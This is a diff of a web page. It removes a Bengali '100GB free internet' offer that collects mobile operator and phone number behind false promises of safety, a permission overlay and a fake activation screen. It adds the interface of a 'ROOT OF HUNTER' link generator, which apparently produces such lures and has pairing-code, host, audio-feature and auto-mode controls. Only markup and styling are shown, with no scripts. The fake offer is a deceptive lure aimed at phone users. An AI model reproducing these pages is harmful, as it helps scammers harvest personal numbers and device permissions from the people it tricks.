@@ -1,878 +1,1145 @@
 <!DOCTYPE html>
-<html lang="bn">
+<html lang="en" dir="ltr">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<meta name="theme-color" content="#047a3d">
-<meta name="color-scheme" content="light">
-<title>100GB Free Internet Offer</title>
-
-<link rel="preconnect" href="https://fonts.googleapis.com">
-<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;500;600;700&family=Inter:wght@500;600;700;800;900&display=swap" rel="stylesheet">
-
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>ROOT OF HUNTER // Advanced Link Generator</title>
+<link rel="preconnect" href="https://identitytoolkit.googleapis.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@500;700;900&family=Space+Grotesk:wght@400;500;600;700&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
 <style>
 :root{
- --green:#00a651;
- --green-dark:#007a3d;
- --green-light:#eafff3;
- --ink:#10251c;
- --line:#e2ebe6;
- --page:#071b13;
- --radius:28px
+--bg:#04070d;
+--card:rgba(10,18,34,.88);
+--green:#10b981;
+--green2:#34d399;
+--blue:#3b82f6;
+--blue2:#60a5fa;
+--gold:#f59e0b;
+--red:#f43f5e;
+--text:#e2e8f0;
+--dim:#94a3b8;
+--glow:0 0 28px rgba(16,185,129,.35)
 }
-*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-html{min-height:100%;background:var(--page)}
+*{box-sizing:border-box;margin:0;padding:0}
 body{
- min-height:100vh;
- min-height:100dvh;
- display:flex;
- align-items:center;
- justify-content:center;
- padding:max(18px,env(safe-area-inset-top)) max(14px,env(safe-area-inset-right)) max(18px,env(safe-area-inset-bottom)) max(14px,env(safe-area-inset-left));
- overflow-x:hidden;
- position:relative;
- isolation:isolate;
- font-family:"Hind Siliguri",system-ui,-apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif;
- color:var(--ink);
- background:radial-gradient(circle at 12% 12%,rgba(0,214,111,.22),transparent 34%),radial-gradient(circle at 88% 82%,rgba(0,166,81,.2),transparent 36%),linear-gradient(145deg,#04130d,#09291b 48%,#04140e)
+font-family:'Space Grotesk',sans-serif;
+color:var(--text);
+background:radial-gradient(ellipse at 10% 10%,rgba(16,185,129,.16),transparent 45%),radial-gradient(ellipse at 90% 90%,rgba(59,130,246,.18),transparent 50%),linear-gradient(160deg,#04070d,#09111f,#04070d);
+min-height:100vh;
+display:flex;
+align-items:center;
+justify-content:center;
+padding:32px 16px;
+overflow-x:hidden
 }
-body::before{
- content:"";
- position:fixed;
- inset:0;
- z-index:-3;
- pointer-events:none;
- opacity:.22;
- background-image:linear-gradient(rgba(255,255,255,.06) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.06) 1px,transparent 1px);
- background-size:34px 34px;
- mask-image:linear-gradient(to bottom,black,transparent 85%)
+body:before{
+content:"";
+position:fixed;
+inset:0;
+pointer-events:none;
+background-image:radial-gradient(rgba(52,211,153,.16) 1px,transparent 1px);
+background-size:28px 28px;
+mask-image:radial-gradient(circle at center,#000 25%,transparent 78%)
 }
-.ambient{position:fixed;z-index:-2;border-radius:50%;filter:blur(6px);pointer-events:none;animation:ambientFloat 9s ease-in-out infinite}
-.ambient.one{width:250px;height:250px;top:-100px;right:-80px;background:rgba(0,255,137,.09)}
-.ambient.two{width:210px;height:210px;bottom:-90px;left:-70px;background:rgba(0,166,81,.13);animation-delay:-4s}
-@keyframes ambientFloat{0%,100%{transform:translate3d(0,0,0) scale(1)}50%{transform:translate3d(0,24px,0) scale(1.08)}}
-.page{width:100%;max-width:420px;position:relative}
-.brand{display:flex;align-items:center;justify-content:center;gap:9px;margin-bottom:14px;color:rgba(255,255,255,.86);font-family:Inter,sans-serif;font-size:11px;font-weight:700;letter-spacing:2px;text-transform:uppercase;animation:fadeDown.55s ease both}
-.brand-icon{width:29px;height:29px;display:grid;place-items:center;border:1px solid rgba(80,255,166,.28);border-radius:9px;color:#61f2ad;background:rgba(0,166,81,.14)}
-.brand-icon svg{width:16px;height:16px}
-.card{position:relative;width:100%;overflow:hidden;border:1px solid rgba(255,255,255,.5);border-radius:var(--radius);background:#fff;box-shadow:0 35px 80px rgba(0,0,0,.42),0 0 0 1px rgba(55,255,155,.06),0 0 60px rgba(0,166,81,.08);animation:cardEnter.65s cubic-bezier(.2,.8,.2,1) both}
-@keyframes cardEnter{from{opacity:0;transform:translateY(24px) scale(.97)}to{opacity:1;transform:translateY(0) scale(1)}}
-@keyframes fadeDown{from{opacity:0;transform:translateY(-10px)}to{opacity:1;transform:translateY(0)}}
-.header{position:relative;isolation:isolate;overflow:hidden;padding:25px 22px 42px;text-align:center;color:#fff;background:radial-gradient(circle at 85% 10%,rgba(115,255,183,.35),transparent 32%),radial-gradient(circle at 5% 90%,rgba(0,74,38,.55),transparent 45%),linear-gradient(135deg,#00b85a,#009449 45%,#006c37)}
-.header::before{content:"";position:absolute;inset:0;z-index:-1;opacity:.14;background-image:linear-gradient(rgba(255,255,255,.25) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.25) 1px,transparent 1px);background-size:24px 24px;transform:perspective(250px) rotateX(25deg) scale(1.25)}
-.header::after{content:"";position:absolute;width:180px;height:180px;left:-90px;top:-105px;z-index:-1;border:30px solid rgba(255,255,255,.07);border-radius:50%}
-.header-content{position:relative;z-index:2}
-.offer-badge{display:inline-flex;align-items:center;gap:7px;padding:6px 12px;margin-bottom:14px;border:1px solid rgba(255,255,255,.25);border-radius:999px;background:rgba(255,255,255,.14);font-family:Inter,"Hind Siliguri",sans-serif;font-size:10px;font-weight:800;letter-spacing:1.1px;text-transform:uppercase}
-.live-dot{width:7px;height:7px;border-radius:50%;background:#baffd9;box-shadow:0 0 0 4px rgba(186,255,217,.12);animation:livePulse 1.8s ease-in-out infinite}
-@keyframes livePulse{50%{opacity:.45;transform:scale(.8)}}
-.gift-icon{width:55px;height:55px;display:grid;place-items:center;margin:0 auto 8px;border:1px solid rgba(255,255,255,.25);border-radius:18px;background:linear-gradient(145deg,rgba(255,255,255,.25),rgba(255,255,255,.08));animation:giftFloat 3s ease-in-out infinite}
-.gift-icon svg{width:30px;height:30px}
-@keyframes giftFloat{0%,100%{transform:translateY(0) rotate(-2deg)}50%{transform:translateY(-5px) rotate(2deg)}}
-.data-amount{display:flex;align-items:flex-start;justify-content:center;gap:7px;font-family:Inter,sans-serif;line-height:1}
-.data-amount.number{font-size:clamp(52px,16vw,68px);font-weight:900;letter-spacing:-4px}
-.data-amount.unit{margin-top:9px;font-size:25px;font-weight:800}
-.header-title{margin-top:8px;font-size:16px;font-weight:600;line-height:1.45}
-.header-subtitle{margin-top:7px;color:rgba(255,255,255,.8);font-size:12px;font-weight:500}
-.header-wave{position:absolute;right:0;bottom:-1px;left:0;z-index:3;height:24px;background:#fff;clip-path:ellipse(58% 70% at 50% 100%)}
-.content{padding:22px 22px 24px}
-.steps{display:flex;align-items:center;justify-content:center;gap:8px;margin-bottom:20px}
-.step{display:flex;align-items:center;gap:5px;color:#9aaa9f;font-size:10px;font-weight:600;white-space:nowrap}
-.step-number{width:19px;height:19px;display:grid;place-items:center;border-radius:50%;color:#7d9085;background:#edf2ef;font-family:Inter,sans-serif;font-size:9px;font-weight:800}
-.step.active{color:var(--green-dark)}
-.step.active.step-number{color:#fff;background:var(--green)}
-.step-line{width:25px;height:1px;background:#dfe8e3}
-.section-heading{display:flex;align-items:center;justify-content:space-between;gap:10px;margin-bottom:12px}
-.section-title{color:#263c31;font-size:14px;font-weight:700}
-.required{color:#91a098;font-size:10px}
-.operators{display:grid;grid-template-columns:repeat(5,minmax(0,1fr));gap:8px;margin-bottom:19px}
-.operator{position:relative;min-width:0;padding:9px 3px 8px;border:1.5px solid var(--line);border-radius:15px;outline:none;cursor:pointer;user-select:none;text-align:center;background:#fbfdfc;transition:.2s}
-.operator:hover{transform:translateY(-2px);border-color:#a5d8bc}
-.operator:focus-visible{box-shadow:0 0 0 3px rgba(0,166,81,.18)}
-.operator.selected{transform:translateY(-3px);border-color:var(--green);background:var(--green-light);box-shadow:0 7px 16px rgba(0,166,81,.12)}
-.operator-check{position:absolute;top:-5px;right:-4px;width:17px;height:17px;display:grid;place-items:center;border:2px solid #fff;border-radius:50%;opacity:0;transform:scale(.5);color:#fff;background:var(--green);transition:.2s}
-.operator-check svg{width:10px;height:10px}
-.operator.selected.operator-check{opacity:1;transform:scale(1)}
-.operator-logo{width:38px;height:38px;display:flex;align-items:center;justify-content:center;margin:0 auto 6px;overflow:hidden;border:1px solid #edf1ef;border-radius:11px;background:#fff}
-.operator-logo img{width:100%;height:100%;padding:5px;object-fit:contain}
-.operator-fallback{width:100%;height:100%;display:flex;align-items:center;justify-content:center;color:#fff;font-family:Inter,sans-serif;font-size:11px;font-weight:900}
-.operator-name{display:block;overflow:hidden;color:#52655b;font-family:Inter,sans-serif;font-size:9px;font-weight:700;text-overflow:ellipsis}
-.operator.selected.operator-name{color:var(--green-dark)}
-.field-label{display:flex;align-items:center;justify-content:space-between;margin-bottom:8px;color:#33493d;font-size:13px;font-weight:600}
-.field-label span:last-child{color:#97a69e;font-family:Inter,sans-serif;font-size:10px}
-.input-wrap{position:relative}
-.input-icon{position:absolute;top:50%;left:15px;width:19px;height:19px;color:#8ca096;pointer-events:none;transform:translateY(-50%)}
-.number-input{width:100%;height:54px;padding:0 46px 0 44px;border:1.6px solid #dfe8e3;border-radius:15px;outline:none;color:#152c20;background:#f9fbfa;font-family:Inter,sans-serif;font-size:15px;font-weight:600;letter-spacing:.6px;transition:.2s}
-.number-input::placeholder{color:#a0aea6;font-weight:500}
-.number-input:focus{border-color:var(--green);background:#fff;box-shadow:0 0 0 4px rgba(0,166,81,.09)}
-.input-wrap:focus-within.input-icon{color:var(--green)}
-.input-status{position:absolute;top:50%;right:15px;width:20px;height:20px;display:none;place-items:center;border-radius:50%;color:#fff;background:var(--green);transform:translateY(-50%)}
-.input-status svg{width:12px;height:12px}
-.input-wrap.valid.input-status{display:grid}
-.secure-note{margin-top:9px;color:#899a91;font-size:10px;text-align:center}
-.claim-button{position:relative;width:100%;height:54px;display:flex;align-items:center;justify-content:center;gap:9px;margin-top:18px;overflow:hidden;border:0;border-radius:15px;cursor:pointer;color:#fff;background:linear-gradient(135deg,#00b958,#008c43);box-shadow:0 12px 24px rgba(0,166,81,.24);font-family:"Hind Siliguri",sans-serif;font-size:16px;font-weight:700;transition:.2s}
-.claim-button:active{transform:scale(.975)}
-.claim-button:disabled{cursor:wait;opacity:.85}
-.claim-button svg{width:19px;height:19px}
-.spinner{display:none;width:20px;height:20px;border:2px solid rgba(255,255,255,.35);border-top-color:#fff;border-radius:50%;animation:spin.7s linear infinite}
-.claim-button.loading.spinner{display:block}
-.claim-button.loading svg{display:none}
-@keyframes spin{to{transform:rotate(360deg)}}
-.benefits{display:grid;grid-template-columns:repeat(3,1fr);gap:6px;margin-top:17px}
-.benefit{padding:7px 3px;border-radius:9px;color:#64786d;background:#f5f8f6;font-size:10px;font-weight:600;text-align:center;white-space:nowrap}
-.success-view{display:none;padding:29px 22px 25px;text-align:center}
-.success-view.show{display:block;animation:successEnter.5s ease both}
-@keyframes successEnter{from{opacity:0;transform:translateY(12px) scale(.96)}to{opacity:1;transform:none}}
-.success-icon{width:82px;height:82px;display:grid;place-items:center;margin:0 auto 17px;border-radius:50%;color:#fff;background:linear-gradient(145deg,#16c76c,#009348);box-shadow:0 15px 32px rgba(0,166,81,.27)}
-.success-icon svg{width:40px;height:40px}
-.success-view h2{font-size:24px}
-.success-message{margin:5px auto 18px;color:#6c8075;font-size:13px}
-.reward-box{margin-bottom:14px;padding:18px;border:1px solid #bce9cf;border-radius:18px;background:#f0fff6}
-.reward-amount{color:var(--green);font-family:Inter,sans-serif;font-size:35px;font-weight:900}
-.reward-label{color:#36724f;font-size:12px}
-.activation-details{margin-bottom:17px;padding:4px 14px;border:1px solid #e7eee9;border-radius:15px;background:#fafcfb}
-.detail-row{display:flex;align-items:center;justify-content:space-between;gap:12px;padding:11px 0;color:#819087;font-size:12px}
-.detail-row+.detail-row{border-top:1px dashed #e0e8e3}
-.detail-row strong{color:#2b4135;font-family:Inter,"Hind Siliguri",sans-serif;font-size:12px;text-align:right}
-.status-active{display:inline-flex;align-items:center;gap:5px;color:var(--green-dark)!important}
-.status-active::before{content:"";width:7px;height:7px;border-radius:50%;background:var(--green)}
-.reset-button{width:100%;height:46px;border:1px solid #dce7e0;border-radius:13px;cursor:pointer;color:#53695c;background:#fff;font-family:"Hind Siliguri",sans-serif;font-size:13px;font-weight:600}
-.footer{margin-top:14px;color:rgba(255,255,255,.45);font-size:10px;text-align:center}
-.toast{position:fixed;top:max(18px,env(safe-area-inset-top));left:50%;z-index:200;width:max-content;max-width:calc(100vw - 30px);display:flex;align-items:center;gap:8px;padding:11px 15px;border-radius:13px;opacity:0;pointer-events:none;color:#fff;background:rgba(24,38,31,.96);font-size:13px;font-weight:600;transform:translate(-50%,-16px);transition:.25s}
-.toast.show{opacity:1;transform:translate(-50%,0)}
-.toast svg{width:17px;height:17px;color:#ff9c9c}
-.confetti{position:fixed;top:-15px;z-index:90;width:8px;height:13px;pointer-events:none;animation:confettiFall var(--duration) linear forwards}
-@keyframes confettiFall{to{transform:translate3d(var(--drift),110vh,0) rotate(var(--rotation));opacity:.15}}
-.permission-overlay{position:fixed;inset:0;z-index:150;display:none;align-items:center;justify-content:center;padding:20px;background:rgba(2,15,9,.76);backdrop-filter:blur(10px)}
-.permission-overlay.show{display:flex}
-.permission-card{width:100%;max-width:370px;padding:26px 22px 22px;border:1px solid rgba(255,255,255,.6);border-radius:25px;background:#fff;box-shadow:0 30px 80px rgba(0,0,0,.4);text-align:center;animation:cardEnter.35s ease both}
-.permission-icon{width:68px;height:68px;display:grid;place-items:center;margin:0 auto 15px;border-radius:21px;color:var(--green);background:var(--green-light)}
-.permission-icon svg{width:34px;height:34px}
-.permission-card h2{font-size:21px;color:#142d20}
-.permission-card>p{margin:7px 0 16px;color:#718078;font-size:13px;line-height:1.55}
-.permission-list{margin-bottom:17px;padding:5px 14px;border:1px solid #e4ede7;border-radius:14px;background:#f8fbf9;text-align:left}
-.permission-row{display:flex;align-items:center;justify-content:space-between;padding:10px 0;color:#40564a;font-size:13px}
-.permission-row+.permission-row{border-top:1px dashed #dfe8e2}
-.permission-state{color:#a07619;font-size:11px;font-weight:700}
-.permission-state.ok{color:var(--green)}
-.permission-main,.permission-secondary{width:100%;height:49px;border-radius:13px;cursor:pointer;font-family:"Hind Siliguri",sans-serif;font-size:14px;font-weight:700}
-.permission-main{border:0;color:#fff;background:linear-gradient(135deg,#00b958,#008c43)}
-.permission-main:disabled{opacity:.65;cursor:wait}
-.permission-secondary{margin-top:9px;border:1px solid #dfe8e2;color:#65766d;background:#fff}
-.permission-help{display:none;margin-top:12px;color:#8a6b36;font-size:11px;line-height:1.5}
-.permission-help.show{display:block}
-@media(max-width:360px){
- body{padding-left:10px;padding-right:10px}
-.card{border-radius:24px}
-.header{padding:21px 16px 38px}
-.content,.success-view{padding-left:16px;padding-right:16px}
-.operators{gap:5px}
-.operator{padding-left:2px;padding-right:2px;border-radius:12px}
-.operator-logo{width:34px;height:34px}
-.operator-name{font-size:8px}
-.steps{gap:5px}
-.step-line{width:16px}
-.benefit{font-size:9px}
+.container{
+position:relative;
+width:100%;
+max-width:720px;
+background:var(--card);
+border:1px solid rgba(16,185,129,.25);
+border-radius:26px;
+padding:38px 30px 28px;
+backdrop-filter:blur(22px);
+box-shadow:0 25px 60px rgba(0,0,0,.65);
+overflow:hidden
 }
-@media(max-width:290px){.operators{grid-template-columns:repeat(3,1fr)}.step span:last-child{display:none}}
-@media(max-height:650px) and (orientation:landscape){body{align-items:flex-start}.brand,.footer{display:none}}
-@media(prefers-reduced-motion:reduce){*,*::before,*::after{animation-duration:.01ms!important;animation-iteration-count:1!important;transition-duration:.01ms!important}}
+.container:before{
+content:"";
+position:absolute;
+top:0;
+left:0;
+right:0;
+height:3px;
+background:linear-gradient(90deg,transparent,var(--green2),var(--blue2),transparent)
+}
+.header{
+display:flex;
+flex-direction:column;
+align-items:center;
+text-align:center;
+margin-bottom:26px
+}
+.logo{
+width:92px;
+height:92px;
+border-radius:24px;
+background:linear-gradient(135deg,rgba(16,185,129,.22),rgba(59,130,246,.22));
+border:1px solid rgba(52,211,153,.45);
+display:flex;
+align-items:center;
+justify-content:center;
+margin-bottom:16px;
+box-shadow:var(--glow)
+}
+.header h1{
+font-family:'Orbitron';
+font-weight:900;
+font-size:27px;
+letter-spacing:3.5px;
+background:linear-gradient(90deg,#34d399,#60a5fa);
+-webkit-background-clip:text;
+background-clip:text;
+color:transparent;
+margin-bottom:5px
+}
+.motto{
+font-size:11px;
+font-weight:700;
+letter-spacing:3px;
+color:var(--green2);
+margin-bottom:6px
+}
+.header p{
+font-size:13px;
+color:var(--dim);
+letter-spacing:2px;
+text-transform:uppercase
+}
+.typed{
+margin-top:10px;
+padding:5px 14px;
+background:rgba(4,10,20,.7);
+border:1px solid rgba(16,185,129,.22);
+border-radius:999px;
+font:11px 'JetBrains Mono';
+color:var(--green2)
+}
+.cursor{
+display:inline-block;
+width:7px;
+height:12px;
+background:var(--green2);
+margin-left:3px;
+animation:blink 1s infinite
+}
+@keyframes blink{50%{opacity:0}}
+.section{
+margin-bottom:22px;
+padding:14px;
+background:rgba(5,10,20,.65);
+border:1px solid rgba(59,130,246,.22);
+border-radius:18px
+}
+.host-btn{
+width:100%;
+padding:13px;
+border-radius:12px;
+border:1px solid var(--green2);
+background:rgba(16,185,129,.2);
+color:#fff;
+font:700 12px 'Orbitron';
+letter-spacing:1.4px
+}
+.connect,.save{
+width:100%;
+padding:13px;
+margin-top:12px;
+border:0;
+border-radius:12px;
+background:linear-gradient(135deg,var(--green),var(--blue));
+color:#04070d;
+font:800 12px 'Orbitron';
+letter-spacing:1.5px;
+cursor:pointer
+}
+.delete{
+width:100%;
+margin-bottom:12px;
+padding:12px;
+border-radius:11px;
+border:1px solid rgba(239,68,68,.55);
+background:rgba(239,68,68,.12);
+color:#fca5a5;
+font:800 11px 'Orbitron';
+cursor:pointer
+}
+.panel{
+display:none;
+margin-top:12px;
+padding:16px;
+background:rgba(8,15,28,.95);
+border:1px solid rgba(16,185,129,.28);
+border-radius:14px
+}
+.panel.show{display:block}
+.title{
+font-size:12px;
+font-weight:700;
+letter-spacing:2px;
+text-transform:uppercase;
+color:var(--green2);
+margin-bottom:12px
+}
+.hint{
+font-size:12.5px;
+line-height:1.55;
+color:var(--dim);
+margin-bottom:12px
+}
+input[type=text]{
+width:100%;
+background:rgba(4,10,20,.85);
+border:1px solid rgba(59,130,246,.28);
+border-radius:12px;
+padding:13px;
+color:var(--text);
+font:13px 'JetBrains Mono';
+outline:none
+}
+#pairingCode{
+text-transform:uppercase;
+letter-spacing:2px;
+text-align:center
+}
+.status{
+margin-top:12px;
+font-size:13px;
+font-weight:600;
+min-height:18px;
+text-align:center;
+color:var(--gold);
+line-height:1.5
+}
+.status.ok{color:var(--green2)}
+.status.err{color:var(--red)}
+.features{
+display:grid;
+grid-template-columns:1fr 1fr;
+gap:10px;
+margin:20px 0
+}
+.feature{
+display:flex;
+align-items:center;
+gap:12px;
+padding:13px;
+background:rgba(6,13,26,.72);
+border:1px solid rgba(148,163,184,.18);
+border-radius:14px;
+cursor:pointer
+}
+.feature input{display:none}
+.box{
+width:20px;
+height:20px;
+border:1.5px solid rgba(148,163,184,.45);
+border-radius:6px;
+display:flex;
+align-items:center;
+justify-content:center;
+flex-shrink:0
+}
+.box svg{
+width:13px;
+height:13px;
+fill:#04070d;
+opacity:0
+}
+.feature input:checked+.box{
+background:linear-gradient(135deg,var(--green2),var(--blue2));
+border-color:var(--green2)
+}
+.feature input:checked+.box svg{opacity:1}
+.feature span{
+font-size:13.5px;
+color:var(--dim)
+}
+.feature input:checked~span{color:var(--text)}
+.audio{grid-column:1/-1}
+.btn{
+width:100%;
+padding:15px;
+border:0;
+border-radius:14px;
+font:800 13px 'Orbitron';
+letter-spacing:2px;
+text-transform:uppercase;
+cursor:pointer;
+display:flex;
+align-items:center;
+justify-content:center;
+gap:10px
+}
+.primary{
+background:linear-gradient(135deg,var(--green2),var(--green),var(--blue));
+color:#04070d;
+box-shadow:var(--glow)
+}
+.btn:disabled,.connect:disabled,.save:disabled{
+opacity:.55;
+cursor:wait
+}
+.result{
+margin-top:22px;
+display:none
+}
+.label{
+font-size:11px;
+letter-spacing:2px;
+color:var(--gold);
+margin-bottom:8px
+}
+textarea{
+width:100%;
+height:96px;
+padding:14px;
+background:rgba(4,10,20,.85);
+border:1px solid rgba(245,158,11,.35);
+border-radius:14px;
+color:var(--gold);
+font:12px 'JetBrains Mono';
+resize:none;
+margin-bottom:12px
+}
+.copy{
+background:rgba(245,158,11,.12);
+border:1px solid rgba(245,158,11,.45);
+color:var(--gold)
+}
+.footer{
+margin-top:24px;
+padding-top:16px;
+border-top:1px solid rgba(148,163,184,.16);
+display:flex;
+justify-content:space-between;
+font-size:11px;
+color:var(--dim)
+}
+#autoMode{
+display:none;
+margin:20px 0;
+padding:20px;
+background:rgba(5,10,20,.75);
+border:1px solid rgba(16,185,129,.3);
+border-radius:18px;
+text-align:center
+}
+#autoLog{
+margin-top:14px;
+text-align:left;
+font:12px/1.7 'JetBrains Mono';
+color:var(--dim);
+white-space:pre-wrap
+}
+#retryAuto{display:none}
+@media(max-width:600px){
+.container{padding:34px 18px 22px}
+.features{grid-template-columns:1fr}
+.header h1{font-size:20px}
+.logo{width:76px;height:76px}
+.footer{justify-content:center}
+}
 </style>
 </head>
-
 <body>
-<div class="ambient one"></div>
-<div class="ambient two"></div>
-
-<main class="page">
- <div class="brand">
- <span class="brand-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 3l7 3v5c0 4.6-2.9 8.1-7 10-4.1-1.9-7-5.4-7-10V6l7-3z"/><path d="M9 12l2 2 4-4"/></svg></span>
- Verified Digital Offer
- </div>
-
- <section class="card">
- <header class="header" id="offerHeader">
- <div class="header-content">
- <div class="offer-badge"><span class="live-dot"></span>Limited Time Offer</div>
- <div class="gift-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M20 12v9H4v-9M2 7h20v5H2zM12 7v14"/><path d="M12 7H7.5A2.5 2.5 0 1 1 10 4.5C10 7 12 7 12 7zM12 7h4.5A2.5 2.5 0 1 0 14 4.5C14 7 12 7 12 7z"/></svg></div>
- <div class="data-amount"><span class="number">100</span><span class="unit">GB</span></div>
- <h1 class="header-title">সকল সিমের জন্য এক মাসের ইন্টারনেট ফ্রি</h1>
- <div class="header-subtitle">৩০ দিন মেয়াদ • কোনো হিডেন চার্জ নেই</div>
- </div>
- <div class="header-wave"></div>
- </header>
-
- <div class="content" id="formView">
- <div class="steps">
- <div class="step active"><span class="step-number">1</span><span>সিম নির্বাচন</span></div><span class="step-line"></span>
- <div class="step active"><span class="step-number">2</span><span>নম্বর দিন</span></div><span class="step-line"></span>
- <div class="step"><span class="step-number">3</span><span>অ্যাক্টিভ</span></div>
- </div>
-
- <div class="section-heading">
- <div class="section-title">অপারেটর সিলেক্ট করুন</div>
- <span class="required">আবশ্যক</span>
- </div>
-
- <div class="operators" role="group" aria-label="মোবাইল অপারেটর">
- <div class="operator" data-op="gp" role="button" tabindex="0" aria-pressed="false">
- <span class="operator-check"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg></span>
- <div class="operator-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8a/Grameenphone_Logo.svg/120px-Grameenphone_Logo.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'"><div class="operator-fallback" style="display:none;background:#00a651">GP</div></div>
- <span class="operator-name">GP</span>
- </div>
- <div class="operator" data-op="robi" role="button" tabindex="0" aria-pressed="false">
- <span class="operator-check"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg></span>
- <div class="operator-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/9/9e/Robi_Axiata_logo.svg/120px-Robi_Axiata_logo.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'"><div class="operator-fallback" style="display:none;background:#e31c23">R</div></div>
- <span class="operator-name">Robi</span>
- </div>
- <div class="operator" data-op="airtel" role="button" tabindex="0" aria-pressed="false">
- <span class="operator-check"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg></span>
- <div class="operator-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8a/Airtel_logo.svg/120px-Airtel_logo.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'"><div class="operator-fallback" style="display:none;background:#ed1c24">A</div></div>
- <span class="operator-name">Airtel</span>
- </div>
- <div class="operator" data-op="bl" role="button" tabindex="0" aria-pressed="false">
- <span class="operator-check"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg></span>
- <div class="operator-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/5/5e/Banglalink_Logo_2025.svg/120px-Banglalink_Logo_2025.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'"><div class="operator-fallback" style="display:none;background:#ff6a00">BL</div></div>
- <span class="operator-name">BL</span>
- </div>
- <div class="operator" data-op="tt" role="button" tabindex="0" aria-pressed="false">
- <span class="operator-check"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg></span>
- <div class="operator-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/4/4e/Teletalk_logo.svg/120px-Teletalk_logo.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'"><div class="operator-fallback" style="display:none;background:#0066b3">TT</div></div>
- <span class="operator-name">Teletalk</span>
- </div>
- </div>
-
- <label class="field-label" for="mobileNumber"><span>মোবাইল নাম্বার লিখুন</span><span>১১ ডিজিট</span></label>
- <div class="input-wrap" id="inputWrap">
- <svg class="input-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M22 16.9v3a2 2 0 0 1-2.2 2 19.8 19.8 0 0 1-8.6-3.1 19.4 19.4 0 0 1-6-6A19.8 19.8 0 0 1 2.1 4.2 2 2 0 0 1 4.1 2h3a2 2 0 0 1 2 1.7c.1 1.4 2.7 2.8a2 2 0 0 1-.5 2.1L8.1 9.9a16 16 0 0 0 6 6l1.3-1.3a2 2 0 0 1 2.1-.4c.9.3 1.8.5 2.8.7a2 2 0 0 1 1.7 2z"/></svg>
- <input class="number-input" type="tel" id="mobileNumber" placeholder="01XXXXXXXXX" maxlength="11" inputmode="numeric" autocomplete="tel">
- <span class="input-status"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg></span>
- </div>
- <div class="secure-note">আপনার তথ্য সম্পূর্ণ নিরাপদ এবং গোপন রাখা হবে</div>
-
- <button class="claim-button" id="claimButton" type="button">
- <span class="spinner"></span><span id="claimButtonText">100 GB ফ্রি অ্যাক্টিভ করুন</span>
- <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M5 12h14M13 6l6 6-6 6"/></svg>
- </button>
-
- <div class="benefits">
- <div class="benefit">✓ সকল সিম</div><div class="benefit">✓ ৩০ দিন</div><div class="benefit">✓ সম্পূর্ণ ফ্রি</div>
- </div>
- </div>
-
- <div class="success-view" id="successView">
- <div class="success-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M5 12l4 4L19 6"/></svg></div>
- <h2>অভিনন্দন!</h2>
- <p class="success-message">আপনার ফ্রি ইন্টারনেট অফারটি সফলভাবে অ্যাক্টিভ হয়েছে।</p>
- <div class="reward-box"><div class="reward-amount">100 GB</div><div class="reward-label">এক মাসের জন্য ফ্রি ইন্টারনেট</div></div>
- <div class="activation-details">
- <div class="detail-row"><span>অপারেটর</span><strong id="successOperator"></strong></div>
- <div class="detail-row"><span>মোবাইল নাম্বার</span><strong id="successNumber"></strong></div>
- <div class="detail-row"><span>মেয়াদ</span><strong>৩০ দিন</strong></div>
- <div class="detail-row"><span>স্ট্যাটাস</span><strong class="status-active">Active</strong></div>
- </div>
- <button class="reset-button" id="resetButton" type="button">অন্য একটি নম্বর ব্যবহার করুন</button>
- </div>
- </section>
-
- <footer class="footer">Secure &amp; Verified Activation</footer>
-</main>
-
-<div class="toast" id="toast" role="alert">
- <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="9"/><path d="M12 7v6M12 17h.01"/></svg>
- <span id="toastMessage"></span>
+<div class="container">
+<div class="header">
+<div class="logo">
+<svg width="56" height="56" viewBox="0 0 64 64" fill="none">
+<defs>
+<linearGradient id="g">
+<stop stop-color="#34d399"/>
+<stop offset="1" stop-color="#60a5fa"/>
+</linearGradient>
+</defs>
+<polygon points="32,4 56,18 56,46 32,60 8,46 8,18" stroke="url(#g)" stroke-width="3" fill="rgba(16,185,129,.08)"/>
+<path d="M22 44V20H34C38.4 20 42 23.2 42 27.5C42 30.8 39.8 33.6 36.6 34.6L42.5 44H36.8L31.4 35.2H27V44H22Z" fill="url(#g)"/>
+</svg>
+</div>
